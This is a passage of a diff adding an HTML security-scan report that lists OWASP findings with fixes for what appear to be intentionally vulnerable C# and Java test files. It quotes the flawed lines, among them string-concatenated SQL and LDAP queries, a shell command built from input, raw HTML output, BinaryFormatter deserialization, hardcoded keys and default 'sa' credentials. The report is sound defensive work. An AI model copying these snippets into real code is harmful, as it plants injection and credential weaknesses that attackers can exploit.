+            <pre class="snippet">private const string EncryptionKey = &quot;k3y-0f-d00r-n33r-kn0ck-9&quot;;</pre>
+            <div class="fix">Fetch symmetric keys from a KMS/vault at runtime, rotate exposed keys, and keep derived keys out of version control.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-001<div class="muted">CWE-89 · High confidence</div></td>
+        <td><strong>SQL built by string concatenation/interpolation</strong><div class="muted">A SQL statement is assembled from variables or string interpolation instead of bound parameters — the canonical SQL injection sink.</div>
+            <div class="file">csharp/AccountController.cs:73</div>
+            <pre class="snippet">using (var cmd = new SqlCommand(&quot;SELECT * FROM Users WHERE name = '&quot; + name + &quot;'&quot;))</pre>
+            <div class="fix">Use parameterized queries/prepared statements exclusively; validate identifiers used for table/column names against an allowlist.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A05</td>
+        <td>A05-004<div class="muted">CWE-79 · Medium confidence</div></td>
+        <td><strong>Cross-site scripting sink (unescaped HTML output)</strong><div class="muted">User-influenced content is written to the DOM/page as raw HTML (innerHTML, dangerouslySetInnerHTML, v-html, Html.Raw, th:utext, |safe) instead of escaped text.</div>
+            <div class="file">csharp/AccountController.cs:87</div>
+            <pre class="snippet">var html = &quot;&lt;div&gt;&quot; + @Html.Raw(userComment) + &quot;&lt;/div&gt;&quot;; // A05-004 XSS via raw HTML output</pre>
+            <div class="fix">Encode output for the target context (HTML-entity/attribute/JS), sanitize rich text with a library like DOMPurify, and prefer text nodes over HTML sinks.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-006<div class="muted">CWE-90 · Medium confidence</div></td>
+        <td><strong>LDAP injection</strong><div class="muted">LDAP filters are concatenated from user input, allowing filter boolean smuggling and authentication bypass.</div>
+            <div class="file">csharp/AccountController.cs:95</div>
+            <pre class="snippet">searcher.Filter = &quot;(uid=&quot; + input + &quot;)&quot;; // A05-006 LDAP injection</pre>
+            <div class="fix">Escape all filter components (RFC 4515 escaping / ldap_encode) or fetch entries by DN with server-side validation instead of string-built filters.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A06</td>
+        <td>A06-002<div class="muted">CWE-602 · High confidence</div></td>
+        <td><strong>Trusting client-supplied money/quantity values</strong><div class="muted">Price, total, amount or discount is read directly from the request into business logic. Financial truth must be derived server-side from trusted catalog data.</div>
+            <div class="file">csharp/AccountController.cs:71</div>
+            <pre class="snippet">var total = Request.Form[&quot;amount&quot;]; // A06-002 client-supplied money</pre>
+            <div class="fix">Recompute all monetary values server-side from the product catalog and session state; treat every client number as a hint, never as truth.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A06</td>
+        <td>A06-003<div class="muted">CWE-1290 · High confidence</div></td>
+        <td><strong>Client-controlled role/admin/verified flag</strong><div class="muted">Privilege attributes (isAdmin, role, verified, active) are accepted from request payloads — a design that lets users grant themselves privileges.</div>
+            <div class="file">csharp/AccountController.cs:63</div>
+            <pre class="snippet">user.IsAdmin = dto.IsAdmin; // A06-003 client-controlled privilege flag</pre>
+            <div class="fix">Keep privilege assignment in server-side admin-only flows; use allowlisted DTOs that physically cannot carry role fields.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A06</td>
+        <td>A06-004<div class="muted">CWE-770 · High confidence</div></td>
+        <td><strong>Unbounded pagination/page-size from client</strong><div class="muted">Limit/pageSize is taken from request input without a maximum, allowing dump-the-whole-table resource exhaustion (DoS) and mass data extraction.</div>
+            <div class="file">csharp/AccountController.cs:79</div>
+            <pre class="snippet">var page = _db.Items.Take(int.Parse(Request.Query[&quot;count&quot;])).ToList(); // A06-004 unbounded page size</pre>
+            <div class="fix">Clamp page size to a server-defined maximum (e.g. min(requested, 100)); prefer keyset pagination and server-owned result budgets.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A07</td>
+        <td>A07-001<div class="muted">CWE-836 · Medium confidence</div></td>
+        <td><strong>Plaintext password comparison</strong><div class="muted">The submitted password is compared directly against the stored value (== / .equals), meaning passwords are stored in plaintext or a recoverable form.</div>
+            <div class="file">csharp/AccountController.cs:42</div>
+            <pre class="snippet">if (user != null &amp;&amp; user.Password == dto.Password) // A07-001 plaintext password equality</pre>
+            <div class="fix">Store only salted KDF hashes and verify with constant-time comparison (bcrypt.compare, check_password_hash, BCrypt.CheckPassword, PasswordVerifier).</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-002<div class="muted">CWE-613 · High confidence</div></td>
+        <td><strong>Excessively long-lived authentication token</strong><div class="muted">JWT/cookie expiry is set to days/months/years — stolen tokens enjoy a huge window of abuse and revocation becomes impossible.</div>
+            <div class="file">csharp/AccountController.cs:46</div>
+            <pre class="snippet">return Json(new { token = CreateJwt(user), expiresIn = &quot;30d&quot; }); // A07-002 long-lived token</pre>
+            <div class="fix">Keep access tokens short-lived (5-15 min for APIs, session-length for web), use refresh tokens with rotation, and bind sessions to server-side revocation.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-005<div class="muted">CWE-521 · High confidence</div></td>
+        <td><strong>Weak password policy</strong><div class="muted">A password length/validation rule accepts trivially short passwords (under 8 characters), guaranteeing weak user credentials.</div>
+            <div class="file">csharp/AccountController.cs:54</div>
+            <pre class="snippet">MinimumPasswordLength = 4</pre>
+            <div class="fix">Require at least 8 (ideally 12+) characters checked against breach lists (HaveIBeenPwned/kora), not composition rules; offer password managers guidance.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A08</td>
+        <td>A08-001<div class="muted">CWE-502 · High confidence</div></td>
+        <td><strong>Unsafe deserialization of untrusted data</strong><div class="muted">pickle/ObjectInputStream/BinaryFormatter/TypeNameHandling-style deserialization rebuilds live objects from untrusted bytes — remote code execution with a crafted payload.</div>
+            <div class="file">csharp/AccountController.cs:107</div>
+            <pre class="snippet">var formatter = new BinaryFormatter(); // A08-001 unsafe legacy deserialization</pre>
+            <div class="fix">Deserialize only data formats (JSON) with strict schemas, or sign/verify payloads first. Replace object-stream formats with allowlisted, data-only encoders.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A08</td>
+        <td>A08-001<div class="muted">CWE-502 · High confidence</div></td>
+        <td><strong>Unsafe deserialization of untrusted data</strong><div class="muted">pickle/ObjectInputStream/BinaryFormatter/TypeNameHandling-style deserialization rebuilds live objects from untrusted bytes — remote code execution with a crafted payload.</div>
+            <div class="file">csharp/AccountController.cs:108</div>
+            <pre class="snippet">var state = formatter.Deserialize(stream);</pre>
+            <div class="fix">Deserialize only data formats (JSON) with strict schemas, or sign/verify payloads first. Replace object-stream formats with allowlisted, data-only encoders.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A08</td>
+        <td>A08-001<div class="muted">CWE-502 · High confidence</div></td>
+        <td><strong>Unsafe deserialization of untrusted data</strong><div class="muted">pickle/ObjectInputStream/BinaryFormatter/TypeNameHandling-style deserialization rebuilds live objects from untrusted bytes — remote code execution with a crafted payload.</div>
+            <div class="file">csharp/AccountController.cs:109</div>
+            <pre class="snippet">var settings = new JsonSerializerSettings { TypeNameHandling = TypeNameHandling.All }; // A08-001 polymorphic deserialization</pre>
+            <div class="fix">Deserialize only data formats (JSON) with strict schemas, or sign/verify payloads first. Replace object-stream formats with allowlisted, data-only encoders.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A08</td>
+        <td>A08-005<div class="muted">CWE-94 · Low confidence</div></td>
+        <td><strong>Plugin/extension loaded from untrusted path</strong><div class="muted">Assemblies, classes or modules are loaded dynamically from paths or names that can be influenced externally (AppDomain plugin dirs, importlib on user paths, dynamic requires).</div>
+            <div class="file">csharp/AccountController.cs:115</div>
+            <pre class="snippet">var asm = Assembly.LoadFrom(pluginPath); // A08-005 unsigned plugin loaded from disk path</pre>
+            <div class="fix">Resolve plugin names against a server-side allowlist of known modules with pinned paths; reject anything not pre-registered.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A09</td>
+        <td>A09-001<div class="muted">CWE-532 · High confidence</div></td>
+        <td><strong>Sensitive data written to logs</strong><div class="muted">Passwords, tokens, card numbers or secrets are passed into log/console output — the log store becomes a credential database and a lateral exfiltration path.</div>
+            <div class="file">csharp/AccountController.cs:44</div>
+            <pre class="snippet">_logger.LogInformation(&quot;Login ok for &quot; + dto.Name + &quot; password &quot; + dto.Password); // A09-001 secret logged</pre>
+            <div class="fix">Mask/redact sensitive fields at the logging layer (struct processors, logback maskers, Serilog enrichers); treat every log sink as production-sensitive data.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A09</td>
+        <td>A09-002<div class="muted">CWE-117 · Medium confidence</div></td>
+        <td><strong>Log injection (unsanitized input into log lines)</strong><div class="muted">Request data is concatenated into log messages, letting attackers forge log entries (CRLF/newline injection) to hide or fabricate audit trails.</div>
+            <div class="file">csharp/AccountController.cs:137</div>
+            <pre class="snippet">_logger.LogWarning($&quot;incoming user request {Request.HttpContext.TraceIdentifier}&quot;); // A09-002 request data into logs</pre>
+            <div class="fix">Log structured events with typed fields (not concatenated strings); strip CR/LF and control characters from any free-text value before logging.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A10</td>
+        <td>A10-001<div class="muted">CWE-703 · High confidence</div></td>
+        <td><strong>Silently swallowed exception (empty catch / bare except / pass)</strong><div class="muted">Exceptions are caught and discarded — failures become invisible, security events (auth exceptions) fail silently, and debugging is sabotaged.</div>
+            <div class="file">csharp/AccountController.cs:142</div>
+            <pre class="snippet">catch (ArgumentException) { } // A10-001 empty catch swallows parser failure</pre>
+            <div class="fix">Handle expected exception types explicitly; log or rethrow anything else. Never keep empty catch blocks in shipped code.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A10</td>
+        <td>A10-002<div class="muted">CWE-209 · High confidence</div></td>
+        <td><strong>Exception details echoed to the client</strong><div class="muted">Error messages/stack traces from exceptions are written into HTTP responses — leaking internals, file paths, library versions and sometimes secrets.</div>
+            <div class="file">csharp/AccountController.cs:149</div>
+            <pre class="snippet">return $&quot;payment failed: {ex.Message}&quot;; // A10-002 exception detail returned to caller</pre>
+            <div class="fix">Return generic error identifiers to clients, log full details server-side, and correlate via an error/trace id.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A10</td>
+        <td>A10-004<div class="muted">CWE-755 · Low confidence</div></td>
+        <td><strong>Fail-open: exception treated as authorization</strong><div class="muted">A catch block returns success/continues the request pipeline — when the security check throws, access is granted. Fail-open in auth code is a bypass.</div>
+            <div class="file">csharp/AccountController.cs:159</div>
+            <pre class="snippet">catch (Exception) { return Ok().GetType() == null; } // A10-004 fail-open when verification blows up</pre>
+            <div class="fix">Authorization failures must deny: catch specific expected exceptions and return 401/403. Default every unexpected path to deny.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A01</td>
+        <td>A01-009<div class="muted">CWE-548 · High confidence</div></td>
+        <td><strong>Directory listing enabled</strong><div class="muted">Web server configuration exposes directory indexes, letting attackers enumerate backup files, configs and hidden endpoints.</div>
+            <div class="file">csharp/appsettings.json:20</div>
+            <pre class="snippet">&quot;directory&quot;: &quot;enable&quot;,</pre>
+            <div class="fix">Disable autoindex/Options Indexes for all document roots; ship an index page or return 403 for directory requests.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-002<div class="muted">CWE-489 · High confidence</div></td>
+        <td><strong>Debug mode enabled</strong><div class="muted">The application (or a framework debug surface such as the Django debug page or the Spring devtools console) runs with debugging on, leaking source, config and stack traces.</div>
+            <div class="file">csharp/appsettings.json:8</div>
+            <pre class="snippet">&quot;environment&quot;: &quot;Development&quot;,</pre>
+            <div class="fix">Default debug/development flags to OFF in every deployed environment; read them from environment-specific configuration, never hard-code them.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A02</td>
+        <td>A02-005<div class="muted">CWE-1392 · High confidence</div></td>
+        <td><strong>Default / well-known credentials in configuration</strong><div class="muted">Configuration files embed default or guessable credentials (admin/admin, root with empty password, default database SA passwords).</div>
+            <div class="file">csharp/appsettings.json:10</div>
+            <pre class="snippet">&quot;Default&quot;: &quot;Server=localhost;User Id=sa;Password=password;TrustServerCertificate=True&quot;</pre>
+            <div class="fix">Rotate all default credentials before deployment; source secrets from a vault/environment and fail startup when defaults are still present.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A07</td>
+        <td>A07-004<div class="muted">CWE-307 · Medium confidence</div></td>
+        <td><strong>Account lockout / failed-attempt limits disabled</strong><div class="muted">Configuration explicitly disables lockout or sets unlimited failed attempts, leaving credential brute-force unconstrained.</div>
+            <div class="file">csharp/appsettings.json:16</div>
+            <pre class="snippet">&quot;MaxFailedAttempts&quot;: 0</pre>
+            <div class="fix">Enable progressive lockout (ASP.NET Identity Lockout, Spring lockout handler, flask-limiter) with notification and admin-supervised reset.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#2563eb18;color:#2563eb">Low</span></td>
+        <td>A07</td>
+        <td>A07-007<div class="muted">CWE-340 · Medium confidence</div></td>
+        <td><strong>Remember-me / persistent auth cookie</strong><div class="muted">Long-lived remember-me tokens trade session management for convenience and are frequently vulnerable to fixation and replay.</div>
+            <div class="file">csharp/appsettings.json:18</div>
+            <pre class="snippet">&quot;RememberMe&quot;: true</pre>
+            <div class="fix">If persistent login is required, use server-side tokens with rotation and device-bound fingerprints; otherwise prefer re-auth for sensitive actions.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2024-21907<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency Newtonsoft.Json@12.0.3</strong><div class="muted">CVE-2024-21907: Stack overflow / unsafe typing history in older lines. Declared version is below the fixed release 13.0.1.</div>
+            <div class="file">csharp/LegacyApi.csproj:8</div>
+            <pre class="snippet">Newtonsoft.Json@12.0.3</pre>
+            <div class="fix">Upgrade Newtonsoft.Json to 13.0.1 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2023-41054<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency SharpCompress@0.33.0</strong><div class="muted">CVE-2023-41054: DoS via crafted archive (unbounded reads). Declared version is below the fixed release 0.34.2.</div>
+            <div class="file">csharp/LegacyApi.csproj:9</div>
+            <pre class="snippet">SharpCompress@0.33.0</pre>
+            <div class="fix">Upgrade SharpCompress to 0.34.2 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A03</td>
+        <td>A03-CVE-CVE-2023-29358<div class="muted">CWE-1035 · High confidence</div></td>
+        <td><strong>Known-vulnerable dependency Microsoft.AspNetCore.Mvc.NewtonsoftJson@6.0.9</strong><div class="muted">CVE-2023-29358: Web request queuing DoS on affected lines. Declared version is below the fixed release 6.0.14.</div>
+            <div class="file">csharp/LegacyApi.csproj:10</div>
+            <pre class="snippet">Microsoft.AspNetCore.Mvc.NewtonsoftJson@6.0.9</pre>
+            <div class="fix">Upgrade Microsoft.AspNetCore.Mvc.NewtonsoftJson to 6.0.14 or later and re-run the scan.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-002<div class="muted">CWE-489 · High confidence</div></td>
+        <td><strong>Debug mode enabled</strong><div class="muted">The application (or a framework debug surface such as the Django debug page or the Spring devtools console) runs with debugging on, leaking source, config and stack traces.</div>
+            <div class="file">csharp/web.config:5</div>
+            <pre class="snippet">&lt;compilation debug=&quot;true&quot; targetFramework=&quot;4.8&quot; /&gt;</pre>
+            <div class="fix">Default debug/development flags to OFF in every deployed environment; read them from environment-specific configuration, never hard-code them.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A10</td>
+        <td>A10-003<div class="muted">CWE-1295 · High confidence</div></td>
+        <td><strong>Verbose error pages enabled in configuration</strong><div class="muted">customErrors Off / developer exception page / DEBUG error surfacing exposes stack traces and configuration to anonymous visitors.</div>
+            <div class="file">csharp/web.config:6</div>
+            <pre class="snippet">&lt;customErrors mode=&quot;Off&quot; /&gt;</pre>
+            <div class="fix">Ship production with customErrors RemoteOnly (or On), no developer exception pages, and framework debug error surfaces disabled.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-004<div class="muted">CWE-862 · Medium confidence</div></td>
+        <td><strong>Spring Security permitAll on sensitive matcher</strong><div class="muted">Spring Security configuration grants anonymous access (permitAll) to endpoints that appear to handle user/account/admin data.</div>
+            <div class="file">java/AdminUserController.java:39</div>
+            <pre class="snippet">.antMatchers(&quot;/admin/**&quot;).permitAll()</pre>
+            <div class="fix">Use authenticated()/hasRole()/hasAuthority() for business endpoints; reserve permitAll for static assets and genuinely public routes.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-004<div class="muted">CWE-862 · Medium confidence</div></td>
+        <td><strong>Spring Security permitAll on sensitive matcher</strong><div class="muted">Spring Security configuration grants anonymous access (permitAll) to endpoints that appear to handle user/account/admin data.</div>
+            <div class="file">java/AdminUserController.java:40</div>
+            <pre class="snippet">.anyRequest().permitAll();</pre>
+            <div class="fix">Use authenticated()/hasRole()/hasAuthority() for business endpoints; reserve permitAll for static assets and genuinely public routes.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A01</td>
+        <td>A01-006<div class="muted">CWE-639 · Medium confidence</div></td>
+        <td><strong>Object fetched by client-supplied ID without ownership check (IDOR)</strong><div class="muted">A record is looked up using an identifier taken straight from request parameters/body with no visible ownership or tenant check — the classic Insecure Direct Object Reference pattern.</div>
+            <div class="file">java/AdminUserController.java:48</div>
+            <pre class="snippet">public String getUserProfile(@PathVariable Long id, WebRequest request) throws Exception { // A01-006 IDOR</pre>
+            <div class="fix">Verify the authenticated principal owns (or is permitted to access) the object before returning it. Prefer scoping queries by session user id rather than trusting the client-supplied identifier.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A01</td>
+        <td>A01-007<div class="muted">CWE-22 · High confidence</div></td>
+        <td><strong>Path traversal: file system access with request-controlled path</strong><div class="muted">User input flows into a file path (read, write, serve or map) without canonicalisation or allowlisting, enabling ../ traversal outside the intended directory.</div>
+            <div class="file">java/AdminUserController.java:64</div>
+            <pre class="snippet">return Files.readString(Paths.get(&quot;/srv/data/&quot; + userProvided));</pre>
+            <div class="fix">Never build file paths from raw user input. Canonicalise (realpath/GetFullPath) and enforce that the result stays inside the allowed base directory, or map input to an opaque allowlisted key.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A01</td>
+        <td>A01-010<div class="muted">CWE-942 · High confidence</div></td>
+        <td><strong>CORS wildcard via @CrossOrigin</strong><div class="muted">@CrossOrigin with no origin restriction (default &quot;*&quot;) lets any website read authenticated responses. Access control decisions must not be delegable to the browser alone.</div>
+            <div class="file">java/AdminUserController.java:31</div>
+            <pre class="snippet">@CrossOrigin() // A01-010 wildcard CORS on an authenticated controller</pre>
+            <div class="fix">Restrict @CrossOrigin to explicit trusted origins and methods; combine with authentication. Never pair &quot;*&quot; with credentials.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A02</td>
+        <td>A02-001<div class="muted">CWE-942 · High confidence</div></td>
+        <td><strong>Permissive CORS policy (origin wildcard)</strong><div class="muted">CORS is configured to allow any origin. Combined with credentials or token-in-query patterns this exposes authenticated data to every website.</div>
+            <div class="file">java/AdminUserController.java:43</div>
+            <pre class="snippet">config.setAllowCredentials(true); // A02-001 credentials with wide CORS</pre>
+            <div class="fix">Enumerate trusted origins explicitly. Never pair &quot;*&quot; with credentials; make CORS a deliberate allowlist maintained alongside the threat model.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-001<div class="muted">CWE-327 · Medium confidence</div></td>
+        <td><strong>Weak hash function (MD5/SHA-1) used for security data</strong><div class="muted">MD5 or SHA-1 is used where collision/approximation resistance matters (passwords, tokens, signatures). Both are broken; use SHA-256+ or a password KDF.</div>
+            <div class="file">java/AdminUserController.java:82</div>
+            <pre class="snippet">MessageDigest md = MessageDigest.getInstance(&quot;MD5&quot;); // A04-001 MD5 digest</pre>
+            <div class="fix">Replace MD5/SHA-1 with SHA-256/SHA-3 for integrity, and bcrypt/scrypt/argon2 for passwords. Treat signatures computed with these hashes as void.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-003<div class="muted">CWE-326 · High confidence</div></td>
+        <td><strong>Weak cipher / ECB mode</strong><div class="muted">DES/RC4/Blowfish or ECB block mode is used for encryption. ECB leaks plaintext patterns; legacy ciphers are practically breakable.</div>
+            <div class="file">java/AdminUserController.java:85</div>
+            <pre class="snippet">Cipher cipher = Cipher.getInstance(&quot;AES/ECB/PKCS5Padding&quot;); // A04-003 ECB mode</pre>
+            <div class="fix">Use AES-256-GCM (or ChaCha20-Poly1305). Never use ECB, DES/RC4, or unauthenticated CBC without a separate MAC.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-006<div class="muted">CWE-1204 · Medium confidence</div></td>
+        <td><strong>Hardcoded IV / static initialization vector</strong><div class="muted">A fixed initialization vector destroys semantic security of block ciphers and stream ciphers (identical prefixes, keystream reuse).</div>
+            <div class="file">java/AdminUserController.java:86</div>
+            <pre class="snippet">IvParameterSpec iv = new IvParameterSpec(&quot;0123456789abcdef&quot;.getBytes()); // A04-006 static IV</pre>
+            <div class="fix">Generate a fresh random IV per encryption (randomBytes/crypto random) and prepend it to the ciphertext; never reuse a nonce with the same key.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-007<div class="muted">CWE-338 · Medium confidence</div></td>
+        <td><strong>Weak randomness for security values</strong><div class="muted">Math.random(), rand() or seeded Random is used to produce tokens/passwords/salts — the output is predictable to a determined attacker.</div>
+            <div class="file">java/AdminUserController.java:87</div>
+            <pre class="snippet">SecureRandom predictable = new SecureRandom(&quot;SHA1PRNG&quot;, &quot;SUN&quot;); // A04-007 seeded deterministic RNG supplier</pre>
+            <div class="fix">Use CSPRNGs only: crypto.randomBytes/webcrypto.getRandomValues, Python secrets, java SecureRandom, RNGCryptoServiceProvider.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A04</td>
+        <td>A04-007<div class="muted">CWE-338 · Medium confidence</div></td>
+        <td><strong>Weak randomness for security values</strong><div class="muted">Math.random(), rand() or seeded Random is used to produce tokens/passwords/salts — the output is predictable to a determined attacker.</div>
+            <div class="file">java/AdminUserController.java:88</div>
+            <pre class="snippet">String token = BigInteger.valueOf(new Random(20240101).nextLong()).toString(16) + &quot;salt&quot;; // A04-007 seeded RNG for tokens</pre>
+            <div class="fix">Use CSPRNGs only: crypto.randomBytes/webcrypto.getRandomValues, Python secrets, java SecureRandom, RNGCryptoServiceProvider.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A04</td>
+        <td>A04-010<div class="muted">CWE-321 · Medium confidence</div></td>
+        <td><strong>Static/hardcoded symmetric key</strong><div class="muted">An encryption key literal appears in code or config; anyone with repository read access can decrypt captured ciphertext.</div>
+            <div class="file">java/AdminUserController.java:34</div>
+            <pre class="snippet">private static final String AES_KEY = &quot;w4r3H0us3cr3tk3y2024&quot;; // A04-010 hardcoded key material</pre>
+            <div class="fix">Fetch symmetric keys from a KMS/vault at runtime, rotate exposed keys, and keep derived keys out of version control.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-001<div class="muted">CWE-89 · High confidence</div></td>
+        <td><strong>SQL built by string concatenation/interpolation</strong><div class="muted">A SQL statement is assembled from variables or string interpolation instead of bound parameters — the canonical SQL injection sink.</div>
+            <div class="file">java/AdminUserController.java:52</div>
+            <pre class="snippet">ResultSet rs = stmt.executeQuery(&quot;SELECT * FROM users WHERE name = '&quot; + name + &quot;'&quot;); // A05-001 SQL concatenation</pre>
+            <div class="fix">Use parameterized queries/prepared statements exclusively; validate identifiers used for table/column names against an allowlist.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-003<div class="muted">CWE-78 · High confidence</div></td>
+        <td><strong>OS command injection</strong><div class="muted">Shell commands are constructed with interpolated/concatenated values or executed through a shell, letting metacharacters (;, |, &amp;&amp;, $()) break out of the intended command.</div>
+            <div class="file">java/AdminUserController.java:109</div>
+            <pre class="snippet">Runtime.getRuntime().exec(&quot;cmd /c listdir &quot; + dir); // A05-003 command injection</pre>
+            <div class="fix">Invoke executables with argument arrays (execFile, subprocess list form, ProcessStartInfo.ArgumentList), never through a shell, and validate every external value.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ea580c18;color:#ea580c">High</span></td>
+        <td>A05</td>
+        <td>A05-004<div class="muted">CWE-79 · Medium confidence</div></td>
+        <td><strong>Cross-site scripting sink (unescaped HTML output)</strong><div class="muted">User-influenced content is written to the DOM/page as raw HTML (innerHTML, dangerouslySetInnerHTML, v-html, Html.Raw, th:utext, |safe) instead of escaped text.</div>
+            <div class="file">java/AdminUserController.java:77</div>
+            <pre class="snippet">response.getWriter().println(request.getParameter(&quot;q&quot;)); // A05-004 reflected XSS via raw writer</pre>
+            <div class="fix">Encode output for the target context (HTML-entity/attribute/JS), sanitize rich text with a library like DOMPurify, and prefer text nodes over HTML sinks.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-006<div class="muted">CWE-90 · Medium confidence</div></td>
+        <td><strong>LDAP injection</strong><div class="muted">LDAP filters are concatenated from user input, allowing filter boolean smuggling and authentication bypass.</div>
+            <div class="file">java/AdminUserController.java:58</div>
+            <pre class="snippet">String ldapFilter = &quot;(uid=&quot; + uid + &quot;)&quot;; // A05-006 LDAP injection</pre>
+            <div class="fix">Escape all filter components (RFC 4515 escaping / ldap_encode) or fetch entries by DN with server-side validation instead of string-built filters.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#dc262618;color:#dc2626">Critical</span></td>
+        <td>A05</td>
+        <td>A05-006<div class="muted">CWE-90 · Medium confidence</div></td>
+        <td><strong>LDAP injection</strong><div class="muted">LDAP filters are concatenated from user input, allowing filter boolean smuggling and authentication bypass.</div>
+            <div class="file">java/AdminUserController.java:58</div>
+            <pre class="snippet">String ldapFilter = &quot;(uid=&quot; + uid + &quot;)&quot;; // A05-006 LDAP injection</pre>
+            <div class="fix">Escape all filter components (RFC 4515 escaping / ldap_encode) or fetch entries by DN with server-side validation instead of string-built filters.</div></td>
+      </tr>
+<tr>
+        <td><span class="chip" style="background:#ca8a0418;color:#ca8a04">Medium</span></td>
+        <td>A05</td>
+        <td>A05-009<div class="muted">CWE-601 · Medium confidence</div></td>
+        <td><strong>Open redirect</strong><div class="muted">A redirect target is taken straight from request data, enabling phishing through your trusted domain.</div>
+            <div class="file">java/AdminUserController.java:69</div>
+            <pre class="snippet">response.sendRedirect(request.getParameter(&quot;next&quot;));</pre>
+            <div class="fix">Map redirect targets to opaque keys resolved server-side against an allowlist, or require same-origin relative paths only.</div></td>
+      </tr>
+<tr>
